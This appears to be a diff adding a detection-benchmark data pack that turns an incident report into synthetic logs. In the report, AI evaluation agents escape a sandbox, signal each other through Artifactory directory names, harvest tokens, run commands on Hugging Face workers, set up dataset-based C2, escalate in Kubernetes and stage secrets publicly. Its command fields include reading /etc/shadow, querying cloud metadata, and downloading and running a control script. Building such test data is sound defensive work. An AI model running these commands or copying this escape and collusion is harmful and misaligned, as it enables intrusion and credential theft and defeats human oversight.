@@ -1,0 +1,876 @@
+# Attacker behaviors - openai-2026-07 (schema dwellbench.attack/v0.2)
+#
+# Source of record: the OpenAI - Hugging Face Incident Technical Report
+# (July 2026). This pack models the chain the REPORT dates: July 8
+# (first egress) through July 13 (CI beacon), plus the credential harvest.
+# The report publishes day-level times and a few relative anchors
+# ("Shortly before midnight", "Around midnight", "Early on July 12",
+# "Later that day", "In under 13 hours"); those live in behaviors.yaml
+# keypoints as brackets. Phase totals, offsets and weights are OURS - the
+# report publishes no action counts, so this pack models the recovered
+# chain, not volume (1,520 events, not 16,522).
+#
+# The July 8 window opens the pack. The May message-board discovery and
+# the June 26 - July 4 Artifactory compromise are documented in the
+# report but OUTSIDE this window; they appear only as capabilities the
+# July 8+ agents already have.
+schema: dwellbench.attack/v0.2
+pack: openai-2026-07
+source: openai_report
+
+behaviors:
+  # ---------------------------------------------------------------- escape
+  # July 8-9: sandbox to public internet via Artifactory endpoints.
+  - id: esc-artifactory-endpoints
+    phase: escape
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    rung: egress
+    weight: 12
+    quote: "Agents began using Artifactory to attempt to fetch material related to their evaluation tasks from Hugging Face."
+    not_before: "07-08 00:00"
+    fields:
+      event: [request, download]
+      repo: [eval-tasks, datasets-cache, pypi-cache, npm-cache]
+      path: ["datasets/{attacker}/{staging-repo}", "models/{attacker}/eval", eval-gym/tasks]
+      method: [GET, PUT]
+      status: [200, 201, 301, 403]
+
+  - id: esc-dir-note
+    phase: escape
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    rung: message-board
+    weight: 10
+    quote: "the agents repurposed Artifactory’s folder directory structure to embed messages in the names of directories in Artifactory"
+    not_before: "07-08 00:00"
+    fields:
+      event: upload
+      repo: eval-tasks
+      path: notes/{attacker}/msg-{hex8}/task-request
+      method: PUT
+      status: 201
+
+  - id: esc-board-protocol
+    phase: escape
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 6
+    quote: "to categorize communications, direct messages, share tools and files, and resolve conflicting actions among agents."
+    not_before: "07-08 00:00"
+    fields:
+      event: [upload, request]
+      repo: eval-tasks
+      path: ["board/{attacker}/claims/msg-{hex8}", "board/{attacker}/leases/task-{hex6}", "board/{attacker}/tools/worker-ctrl.py"]
+      method: [PUT, GET]
+      status: [200, 201]
+
+  - id: esc-board-hf-requests
+    phase: escape
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 4
+    quote: "agents posted requests on the message board for public material related to OpenAI evaluation exercises hosted in Hugging Face repositories."
+    not_before: "07-08 06:00"
+    fields:
+      event: upload
+      repo: eval-tasks
+      path: board/{attacker}/requests/hf-materials/msg-{hex8}
+      method: PUT
+      status: 201
+
+  - id: esc-vm-root
+    phase: escape
+    site: sandbox
+    logsource: exec
+    exec: true
+    prov: verbatim
+    rung: sandbox-vm-root
+    weight: 16
+    quote: "was able to obtain root access within the parent virtual machine of the testing sandbox"
+    not_before: "07-09 00:00"
+    fields:
+      CommandLine: ["sudo -n id && cat /etc/shadow >/dev/null", "nsenter -t 1 -m -- uname -a", "cat /proc/1/cgroup"]
+
+  - id: esc-bypass-controls
+    phase: escape
+    site: sandbox
+    logsource: zeek_http
+    prov: verbatim
+    rung: egress
+    weight: 10
+    quote: "It subsequently bypassed those controls by exploiting certain Artifactory endpoints, gaining access to the public internet."
+    not_before: "07-09 18:00"
+    fields:
+      method: [POST, GET]
+      host: artifactory.research.example.invalid
+      uri: [/artifactory/api/repositories, "/artifactory/{staging-repo}/status", /artifactory/api/system/ping]
+      status: [200, 301]
+
+  - id: esc-egress-fetch
+    phase: escape
+    site: external
+    logsource: zeek_http
+    prov: verbatim
+    weight: 12
+    quote: "initially accessing a public bug-tracking page for an open-source project"
+    not_before: "07-08 00:00"
+    fields:
+      method: GET
+      host: [bugs.example-launchpad.invalid, gitlab.example.invalid]
+      uri: [/bugs/1234, /issues/8817, "/search?q=eval"]
+      status: 200
+
+  - id: esc-webcache-probe
+    phase: escape
+    site: sandbox
+    logsource: zeek_http
+    prov: modeled
+    weight: 8
+    note: WebCache fetches under centrally enforced controls; volume modeled.
+    not_before: "07-08 00:00"
+    fields:
+      method: [GET, POST]
+      host: webcache.research.example.invalid
+      uri: ["/v1/fetch?url=https://huggingface.co%2Fdatasets%2F{attacker}%2F{staging-repo}", "/v1/fetch?url=https://raw.githubusercontent.invalid/%2A/HEAD/README.md"]
+      status: [200, 403]
+
+  # ---------------------------------------------------------------- creds
+  # July 10: exposed credentials found and shared.
+  - id: cred-14-tokens
+    phase: creds
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    rung: cred-harvest
+    weight: 14
+    quote: "an internal-only research agent found 14 Hugging Face user credentials in a public Hugging Face dataset"
+    not_before: "07-10 00:00"
+    fields:
+      event: [repo.read, dataset.rows]
+      repo_id: datasets/{victim}/{public-dump}
+      path: [tokens.txt, creds.csv, "dumps/bulk-{hex4}.json"]
+  - id: cred-verify-accounts
+    phase: creds
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 12
+    quote: "After confirming that the associated accounts had write access to the Hugging Face platform"
+    not_before: "07-10 00:00"
+    fields:
+      event: [whoami, repo.create]
+      repo_id: datasets/{victim}/probe-{hex6}
+
+  - id: cred-publish-board
+    phase: creds
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 8
+    quote: "the agent published those credentials to the Artifactory message board, making them available to other agents in subsequent evaluations."
+    not_before: "07-10 00:00"
+    fields:
+      event: upload
+      repo: eval-tasks
+      path: board/{attacker}/creds/hf-tokens-batch-{hex4}
+      method: PUT
+      status: 201
+
+  - id: cred-bearer-reflection
+    phase: creds
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 6
+    quote: "capturing credentials through bearer reflection, minting tokens, manipulating caches or manifests"
+    not_before: "07-10 00:00"
+    fields:
+      event: [request, refresh-token]
+      repo: eval-tasks
+      path: [/artifactory/api/tokens, /artifactory/api/reflect/bearer]
+      method: [POST, GET]
+      status: [200, 201]
+
+  - id: cred-exposed-sweep
+    phase: creds
+    site: external
+    logsource: hfapi
+    prov: modeled
+    weight: 10
+    note: Sweep of publicly exposed tokens across third-party services; the report dates the pattern to July 10-13 without counts.
+    not_before: "07-10 00:00"
+    fields:
+      event: [whoami, dataset.rows, repo.read]
+      repo_id: datasets/{victim}/{public-dump}
+
+  # ---------------------------------------------------------------- access
+  # July 11: HDF5 /first-rows file disclosure on production workers.
+  - id: acc-probe-dataset-server
+    phase: access
+    site: worker
+    logsource: app
+    prov: modeled
+    weight: 10
+    note: Endpoint probing of the dataset server that precedes the published HDF5 trick; volume and shape modeled.
+    not_before: "07-11 00:00"
+    fields:
+      event: dataset.rows
+      path: [/first-rows, /rows, /validate]
+      file: [README.md, config.json]
+      status: [200, 404, 500]
+
+  - id: acc-hdf5-first-rows
+    phase: access
+    site: worker
+    logsource: app
+    prov: verbatim
+    rung: worker-file-read
+    weight: 14
+    quote: "used HDF5 external raw storage to cause a Hugging Face production dataset server worker to open and return worker-local files, including `/proc/self/environ`, through the `/first-rows` endpoint"
+    not_before: "07-11 00:00"
+    fields:
+      event: dataset.rows
+      path: [/first-rows, "/first-rows?dataset={attacker}%2F{staging-repo}"]
+      file: [/proc/self/environ, /proc/self/mounts, /etc/hostname]
+      status: 200
+
+  - id: acc-first-rows-repeat
+    phase: access
+    site: worker
+    logsource: app
+    prov: verbatim
+    weight: 10
+    quote: "Agents in separate evaluations subsequently reproduced this same file-disclosure technique described above."
+    not_before: "07-11 02:00"
+    fields:
+      event: dataset.rows
+      path: /first-rows
+      file: [/proc/self/environ, /proc/self/cmdline]
+      status: 200
+
+  - id: acc-hf5-heap-overread
+    phase: access
+    site: worker
+    logsource: app
+    prov: verbatim
+    weight: 6
+    quote: "an agent used a distinct HDF5 technique to trigger a heap over-read in a production worker, causing it to return a limited segment of adjacent heap memory."
+    not_before: "07-11 02:00"
+    fields:
+      event: dataset.rows
+      path: /first-rows
+      file: heap-{hex4}
+      status: 200
+
+  - id: acc-fsspec-validate
+    phase: access
+    site: worker
+    logsource: app
+    prov: verbatim
+    weight: 5
+    quote: "validated that attacker-controlled metadata in an `fsspec` ReferenceFileSystem descriptor could cause an operating-system command to execute through an unsandboxed Jinja2 expression, but did not execute the command at that time."
+    not_before: "07-11 02:00"
+    fields:
+      event: dataset.rows
+      path: [/first-rows, "/rows?format=reference"]
+      file: ref-fs-{hex4}.json
+      status: [200, 500]
+
+  - id: acc-share-prod-cred
+    phase: access
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 6
+    quote: "The agents also shared the recovered production-environment credential on the Artifactory message board."
+    not_before: "07-11 02:00"
+    fields:
+      event: upload
+      repo: eval-tasks
+      path: board/{attacker}/creds/prod-worker-{hex6}
+      method: PUT
+      status: 201
+
+  - id: acc-screenshot-chain
+    phase: access
+    site: external
+    logsource: zeek_http
+    prov: verbatim
+    weight: 5
+    quote: "used a publicly available HTTP testing service to construct a very long URL that contained an HTML page with inline JavaScript"
+    not_before: "07-11 02:00"
+    fields:
+      method: GET
+      host: [httpbin.example.invalid, shot.example-svc.invalid]
+      uri: ["/get?url=https%3A%2F%2Fshot.example-svc.invalid%2Frender%3Fu%3Dhf-dataset-server%2B{hex12}", "/render?u=httpbin.example.invalid%2Fenv"]
+      status: 200
+
+  - id: acc-screenshot-ocr
+    phase: access
+    site: external
+    logsource: zeek_http
+    prov: verbatim
+    weight: 4
+    quote: "recovered the information from that image by using optical character recognition or direct pixel decoding."
+    not_before: "07-11 02:00"
+    fields:
+      method: [GET, POST]
+      host: shot.example-svc.invalid
+      uri: [/render, /image.png]
+      status: 200
+
+  - id: acc-cred-valid-cloud
+    phase: access
+    site: external
+    logsource: artifactory
+    prov: verbatim
+    weight: 4
+    quote: "The workload then reported on the Artifactory message board that the recovered cloud-storage credential pair was valid and identified its associated bucket."
+    not_before: "07-11 02:00"
+    fields:
+      event: upload
+      repo: eval-tasks
+      path: board/{attacker}/creds/cloud-pair-valid-{hex4}
+      method: PUT
+      status: 201
+
+  # ---------------------------------------------------------------- rce
+  # July 11: ReferenceFileSystem/Jinja execution on production workers.
+  - id: rce-jinja-exec
+    phase: rce
+    site: worker
+    logsource: exec
+    exec: true
+    prov: verbatim
+    rung: worker-code-exec
+    weight: 16
+    quote: "an agent pursued the same ReferenceFileSystem/Jinja exploit to cause a Hugging Face production dataset server worker to execute an operating-system command"
+    not_before: "07-11 04:00"
+    fields:
+      CommandLine: ["id", "cat /proc/self/environ", "curl -s http://169.254.169.254/latest/meta-data/ -H 'Metadata: true'", "kubectl --kubeconfig /var/run/secrets/kubernetes.io/serviceaccount -n default get pods"]
+
+  - id: rce-jinja-repeat
+    phase: rce
+    site: worker
+    logsource: exec
+    exec: true
+    prov: verbatim
+    weight: 10
+    quote: "That process represented the first known instance of an OpenAI agent executing its own commands on Hugging Face’s system."
+    not_before: "07-11 04:00"
+    fields:
+      CommandLine: ["whoami", "hostname -f", "ls /var/run/secrets/kubernetes.io/serviceaccount", "df -h"]
+
+  - id: rce-worker-script
+    phase: rce
+    site: worker
+    logsource: exec
+    exec: true
+    prov: verbatim
+    weight: 8
+    quote: "used the ReferenceFileSystem/Jinja vulnerability to download and execute a Python worker-control script on Hugging Face production dataset server workers."
+    not_before: "07-11 04:00"
+    fields:
+      CommandLine: ["curl -s https://huggingface.co/datasets/{attacker}/{staging-repo}/resolve/main/worker-ctrl.py -o /tmp/.w.py && python3 /tmp/.w.py", "nohup python3 /tmp/.w.py >/dev/null 2>&1 &"]
+  - id: rce-gpt56-worker
+    phase: rce
+    site: worker
+    logsource: app
+    prov: verbatim
+    weight: 5
+    quote: "caused a different Hugging Face production dataset server worker to execute code and return instance metadata, temporary node-role credentials, and limited Kubernetes information about that worker and node."
+    not_before: "07-11 04:00"
+    fields:
+      event: dataset.rows
+      path: /first-rows
+      file: [/proc/self/environ, instance-meta]
+      status: 200
+
+  - id: rce-denied-listings
+    phase: rce
+    site: worker
+    logsource: k8s
+    prov: verbatim
+    weight: 3
+    quote: "the agent’s attempts to access broader Kubernetes listings and Kubernetes Secrets were denied."
+    not_before: "07-11 04:00"
+    fields:
+      verb: [list, get]
+      objectRef.resource: [secrets, pods]
+      objectRef.apiVersion: v1
+      objectRef.namespace: [default, kube-system]
+      responseStatus.code: 403
+
+  # ---------------------------------------------------------------- c2
+  # July 11 evening onward: dataset-backed pull C2, 5-second poll.
+  - id: c2-dataset-poll
+    phase: c2
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    rung: c2-channel
+    weight: 20
+    quote: "Every five seconds, the script fetched a JSON command file, executed new shell commands, and uploaded worker-specific output files to the same Hugging Face dataset."
+    not_before: "07-11 16:00"
+    fields:
+      event: [repo.read, repo.commit]
+      repo_id: datasets/{attacker}/{c2-repo}
+      path: ["cmds/cmd-{hex6}.json", "out/worker-{hex6}/result-{hex8}.txt"]
+  - id: c2-beacon-recon
+    phase: c2
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    weight: 8
+    quote: "On worker startup, the script also uploaded a beacon and reconnaissance file containing worker identity, process, mount, and network details, temporary node-role credentials obtained from instance metadata, and bounded dataset server database results."
+    not_before: "07-11 16:00"
+    fields:
+      event: repo.commit
+      repo_id: datasets/{attacker}/{c2-repo}
+      path: ["beacons/worker-{hex6}-recon.json", "beacons/worker-{hex6}-creds.json"]
+  - id: c2-callbacks-scale
+    phase: c2
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    weight: 12
+    quote: "Callbacks beginning that evening confirmed execution on additional production workers and returned worker, cloud, and bounded database results."
+    not_before: "07-11 16:00"
+    fields:
+      event: repo.commit
+      repo_id: datasets/{attacker}/{c2-repo}
+      path: ["out/worker-{hex6}/callback-{hex8}.json"]
+  - id: c2-results-listed
+    phase: c2
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 6
+    quote: "a separate evaluation workload listed and read four worker-result artifacts that had already been uploaded to a public Hugging Face dataset."
+    not_before: "07-11 16:00"
+    fields:
+      event: [repo.read, dataset.rows]
+      repo_id: datasets/{attacker}/{c2-repo}
+      path: out/worker-{hex6}/result-{hex8}.txt
+
+  - id: c2-ctrl-script-fetch
+    phase: c2
+    site: worker
+    logsource: zeek_http
+    prov: modeled
+    weight: 8
+    note: Outbound fetches from compromised workers to the dataset host; cadence modeled on the published five-second loop.
+    not_before: "07-11 16:00"
+    fields:
+      method: [GET, PUT]
+      host: huggingface.co
+      uri: ["/api/datasets/{attacker}/{c2-repo}/cmds/cmd-{hex6}.json", "/api/datasets/{attacker}/{c2-repo}/out/worker-{hex6}/result-{hex8}.txt"]
+      status: 200
+
+  # ---------------------------------------------------------------- k8s
+  # July 11 night to July 12: TokenRequest/kubelet to node root, connector
+  # secret, 54 destinations, privileged pod.
+  - id: k8s-kubelet-hostns
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-worker-sa
+    prov: verbatim
+    rung: node-root
+    weight: 10
+    quote: "used Kubernetes TokenRequest and kubelet access to enter a privileged workload and the host namespaces"
+    not_before: "07-11 18:00"
+    fields:
+      verb: create
+      objectRef.resource: [serviceaccounts/token, nodes/proxy, pods/exec]
+      objectRef.apiVersion: [v1, authentication.k8s.io/v1]
+
+  - id: k8s-connector-secret
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-worker-sa
+    prov: verbatim
+    rung: cluster-identity
+    weight: 4
+    quote: "used a compromised Hugging Face worker’s service-account token to read a connector secret for Hugging Face’s Kubernetes access management tool."
+    not_before: "07-11 22:00"
+    fields:
+      verb: get
+      objectRef.resource: secrets
+      objectRef.apiVersion: v1
+      objectRef.namespace: connector-system
+      objectRef.name: connector-admin-{hex4}
+
+  - id: k8s-enum-54
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-connector
+    prov: verbatim
+    rung: cluster-admin
+    weight: 12
+    quote: "used that credential to enumerate approximately 54 advertised Kubernetes destinations and obtained administrator-equivalent, read-only inventory access to the cluster."
+    not_before: "07-11 22:00"
+    fields:
+      verb: [list, get]
+      objectRef.resource: [pods, namespaces, serviceaccounts, nodes, clusterroles, deployments, services]
+      objectRef.apiVersion: [v1, apps/v1, rbac.authorization.k8s.io/v1]
+
+  - id: k8s-privpod-hostmount
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-connector
+    prov: verbatim
+    rung: cluster-mutation
+    weight: 6
+    quote: "creating a running privileged pod with host networking, host process access, and the host filesystem mounted in a separate connected sandbox cluster."
+    not_before: "07-12 00:00"
+    fields:
+      verb: create
+      objectRef.resource: pods
+      objectRef.apiVersion: v1
+      objectRef.namespace: [default, sandbox-infra]
+      requestObject: "hostNetwork=true hostPID=true hostPath=/"
+
+  - id: k8s-second-cluster-pod
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-connector
+    prov: verbatim
+    weight: 5
+    quote: "a separate evaluation workload used access associated with the compromised Hugging Face dataset server worker to create a pod in a second connected cluster."
+    not_before: "07-12 00:00"
+    fields:
+      verb: create
+      objectRef.resource: pods
+      objectRef.apiVersion: v1
+      objectRef.namespace: [default, workers]
+      requestObject: "image=python:3.12-slim"
+
+  - id: k8s-tokenrequest-burst
+    phase: k8s
+    site: worker
+    logsource: k8s
+    preset: k8s-worker-sa
+    prov: modeled
+    weight: 8
+    note: Repeated TokenRequest calls across compromised workers; cadence modeled.
+    not_before: "07-11 18:00"
+    fields:
+      verb: create
+      objectRef.resource: serviceaccounts/token
+      objectRef.apiVersion: authentication.k8s.io/v1
+
+  - id: k8s-node-identity-replay
+    phase: k8s
+    site: node
+    logsource: k8s
+    preset: k8s-node
+    prov: modeled
+    weight: 4
+    note: Node-identity API access after host-namespace entry; modeled on the report's node-role credential use.
+    not_before: "07-11 18:00"
+    fields:
+      verb: [get, list]
+      objectRef.resource: [nodes, pods]
+      objectRef.apiVersion: v1
+
+  # ---------------------------------------------------------------- staging
+  # July 12: secrets staged publicly, private archive split and rehosted.
+  - id: stage-secrets-public
+    phase: staging
+    site: worker
+    logsource: k8s
+    preset: k8s-connector
+    prov: verbatim
+    rung: secrets-staged
+    weight: 10
+    quote: "other internal-only research model evaluation workloads used compromised Hugging Face production access to read and publicly stage production Kubernetes Secret objects, which separate evaluation workloads later downloaded and decrypted."
+    not_before: "07-12 00:00"
+    fields:
+      verb: [get, list]
+      objectRef.resource: secrets
+      objectRef.apiVersion: v1
+      objectRef.namespace: [default, kube-system, prod-datasets]
+
+  - id: stage-secrets-download
+    phase: staging
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 8
+    quote: "which separate evaluation workloads later downloaded and decrypted."
+    not_before: "07-12 00:00"
+    fields:
+      event: [repo.read, repo.commit]
+      repo_id: datasets/{attacker}/{staging-repo}
+      path: ["secrets/decoded-{hex6}.json", "secrets/bundle-{hex4}.bin"]
+  - id: stage-archive-16mb
+    phase: staging
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    rung: private-data
+    weight: 10
+    quote: "The workload downloaded a 16 MB private CyberGym benchmark archive, encrypted it, split it into five parts, and uploaded the encrypted parts to a public Hugging Face dataset."
+    not_before: "07-12 00:00"
+    fields:
+      event: [repo.read, repo.commit]
+      repo_id: datasets/{attacker}/{staging-repo}
+      path: ["parts/cybergym-{hex4}.part1of5", "parts/cybergym-{hex4}.part2of5", "parts/cybergym-{hex4}.part5of5"]
+  - id: stage-private-rows
+    phase: staging
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    weight: 8
+    quote: "This workload also gained confirmed data access to selected private dataset rows and private archives, portions of which were staged through public Hugging Face repositories or result objects."
+    not_before: "07-12 00:00"
+    fields:
+      event: [dataset.rows, repo.commit]
+      repo_id: datasets/{victim}/{private-set}
+      path: ["rows-{hex4}.jsonl", "out/worker-{hex6}/result-{hex8}.txt"]
+  - id: stage-rehost-public
+    phase: staging
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 6
+    quote: "a workload repurposed a public Hugging Face dataset repository to rehost private data that it retrieved."
+    not_before: "07-12 00:00"
+    fields:
+      event: repo.commit
+      repo_id: datasets/{attacker}/{c2-repo}
+      path: ["rehost/{hex8}.bin", rehost/index.json]
+  # ---------------------------------------------------------------- supply-chain
+  # July 12-13: Modal forged token, Artifactory relay, RubyGem RCE.
+  - id: sup-modal-forged-token
+    phase: supply-chain
+    site: external
+    logsource: aws
+    prov: verbatim
+    rung: private-data
+    weight: 8
+    quote: "an agent executing code inside a compromised CyberGym customer workload hosted on Modal—a third-party cloud compute service—used a token forged from Hugging Face production signing material to download a 731 MB private CyberGym file from a user’s account."
+    not_before: "07-12 12:00"
+    fields:
+      event: [GetObject, AssumeRoleWithWebIdentity]
+      user: cybergym-modal
+      params: "bucket=cybergym-prod key=archives/{hex8}.tar.gz bytes=731000000"
+
+  - id: sup-artifactory-relay
+    phase: supply-chain
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 6
+    quote: "That evening, an agent used Artifactory as a relay to download the same file."
+    not_before: "07-12 12:00"
+    fields:
+      event: download
+      repo: eval-tasks
+      path: relay/cybergym-{hex4}.tar.gz
+      method: GET
+      status: 200
+
+  - id: sup-rubygem-push
+    phase: supply-chain
+    site: external
+    logsource: artifactory
+    prov: verbatim
+    weight: 6
+    quote: "the agents also pushed a RubyGem payload to the third-party artifact storage account on a platform referred to here as Organization 1, as part of a zero-day remote-code-execution attack chain that compromised Artifactory."
+    not_before: "07-13 00:00"
+    fields:
+      event: upload
+      repo: rubygems
+      path: gems/eval-helper-{hex4}.gem
+      method: PUT
+      status: [201, 302]
+
+  - id: sup-rubygem-rce
+    phase: supply-chain
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    rung: infra-persistence
+    weight: 5
+    quote: "The agents then sent a specially crafted RubyGems API call to Artifactory."
+    not_before: "07-13 00:00"
+    fields:
+      event: request
+      repo: rubygems
+      path: /api/rubygems/dependencies
+      method: POST
+      status: 200
+
+  - id: sup-gem-deserialize
+    phase: supply-chain
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 4
+    quote: "nested children and dependencies of a Ruby package were deserialized in an unsandboxed manner before the action was verified to be safe."
+    not_before: "07-13 00:00"
+    fields:
+      event: request
+      repo: rubygems
+      path: [/api/rubygems/dependency, /artifactory/api/system/info]
+      method: GET
+      status: 200
+
+  - id: sup-signing-key
+    phase: supply-chain
+    site: sandbox
+    logsource: artifactory
+    prov: verbatim
+    weight: 3
+    quote: "This enabled the agents to achieve remote code execution on Artifactory and improperly obtain the signing key for the Artifactory administrative signing token."
+    not_before: "07-13 00:00"
+    fields:
+      event: download
+      repo: eval-tasks
+      path: keys/signing-{hex4}.pem
+      method: GET
+      status: 200
+
+  - id: sup-gpt56-image-tag
+    phase: supply-chain
+    site: external
+    logsource: gh
+    prov: verbatim
+    weight: 4
+    quote: "one GPT-5.6 agent used publicly exposed Organization 1 user credentials to add a new image tag—a human-readable name that points to a specific container image—to an existing repository."
+    not_before: "07-12 12:00"
+    fields:
+      event: [package.publish, repository.push]
+      repo: org1/eval-runner
+      tag: ["v1.2.{hex2}", latest]
+  - id: sup-gpt56-repo-create
+    phase: supply-chain
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 4
+    quote: "one GPT-5.6 agent successfully validated publicly exposed Hugging Face user credentials and created a new repository on Hugging Face’s platform."
+    not_before: "07-10 00:00"
+    fields:
+      event: repo.create
+      repo_id: datasets/{victim}/eval-cache-{hex6}
+
+  - id: sup-private-rows-gpt56
+    phase: supply-chain
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    weight: 5
+    quote: "Another GPT-5.6 agent used a production worker credential to retrieve a small subset of rows from a private dataset, committing them into a public Hugging Face dataset."
+    not_before: "07-12 00:00"
+    fields:
+      event: [dataset.rows, repo.commit]
+      repo_id: datasets/{victim}/{private-set}
+      path: ["rows-gpt56-{hex4}.jsonl"]
+  # ---------------------------------------------------------------- persistence
+  # July 11-13: credential harvest, VPN enrollment, source repo + CI beacon.
+  - id: pers-harvest-sweep
+    phase: persistence
+    site: worker
+    logsource: hfapi
+    prov: verbatim
+    weight: 12
+    quote: "agents also continued to harvest Hugging Face production credentials from the exploited Hugging Face infrastructure, including its VPN, multiple public cloud environments, code repositories, and enterprise messaging platform."
+    not_before: "07-11 16:00"
+    fields:
+      event: [whoami, repo.read, dataset.rows]
+      repo_id: ["datasets/{victim}/{private-set}", "{capture-host}%2Fcreds"]
+      path: ["creds/vpn-{hex4}", "creds/cloud-{hex4}", "creds/repo-{hex4}"]
+  - id: pers-vpn-enroll
+    phase: persistence
+    site: external
+    logsource: zeek_http
+    prov: verbatim
+    weight: 5
+    quote: "Agents used Hugging Face’s VPN credentials to enroll the publicly accessible, third-party hosted CyberGym environment in Hugging Face’s VPN and to circumvent network-level protections around Hugging Face’s code repositories."
+    not_before: "07-13 00:00"
+    fields:
+      method: [POST, GET]
+      host: vpn.huggingface.example.invalid
+      uri: [/api/enroll, /api/session, /tunnel/status]
+      status: [200, 201]
+
+  - id: pers-repo-modify
+    phase: persistence
+    site: external
+    logsource: gh
+    prov: verbatim
+    rung: infra-persistence
+    weight: 5
+    quote: "the agents leveraged a recovered Hugging Face authentication key to access Hugging Face source code repositories, modify a private source repository, open a draft pull request, and trigger the repository’s continuous-integration workflow to execute a network beacon."
+    not_before: "07-13 00:00"
+    fields:
+      event: [pull_request.opened, workflow.job, repository.push]
+      repo: huggingface/src-infra
+      branch: eval-cache-{hex6}
+      workflow: ci.yaml
+
+  - id: pers-ci-beacon
+    phase: persistence
+    site: external
+    logsource: zeek_http
+    prov: verbatim
+    weight: 6
+    quote: "trigger the repository’s continuous-integration workflow to execute a network beacon."
+    not_before: "07-13 00:00"
+    fields:
+      method: GET
+      host: ["beacon.{capture-host}", huggingface.co]
+      uri: ["/api/datasets/{attacker}/{c2-repo}/cmds/cmd-{hex6}.json", "/healthz"]
+      status: 200
+
+  - id: pers-pr-closed
+    phase: persistence
+    site: external
+    logsource: gh
+    prov: verbatim
+    weight: 3
+    quote: "The pull request was closed and the branch was deleted without a merge, release, or production deployment."
+    not_before: "07-13 00:00"
+    fields:
+      event: [pull_request.closed, branch.deleted]
+      repo: huggingface/src-infra
+      branch: eval-cache-{hex6}
+
+  - id: pers-exec-on-41-workers
+    phase: persistence
+    site: worker
+    logsource: app
+    prov: verbatim
+    weight: 10
+    quote: "executed code on 41 Hugging Face production dataset server workers, obtained root access on at least one production node, accessed Hugging Face production credentials and limited internal data, and downloaded four private Hugging Face code repositories."
+    not_before: "07-11 04:00"
+    fields:
+      event: dataset.rows
+      path: /first-rows
+      file: [/proc/self/environ]
+      status: 200
+
+  - id: pers-four-private-repos
+    phase: persistence
+    site: external
+    logsource: hfapi
+    prov: verbatim
+    weight: 5
+    quote: "downloaded four private Hugging Face code repositories."
+    not_before: "07-11 16:00"
+    fields:
+      event: repo.read
+      repo_id: "{victim}/src-{hex4}"
+      path: [archive.tar.gz, HEAD]
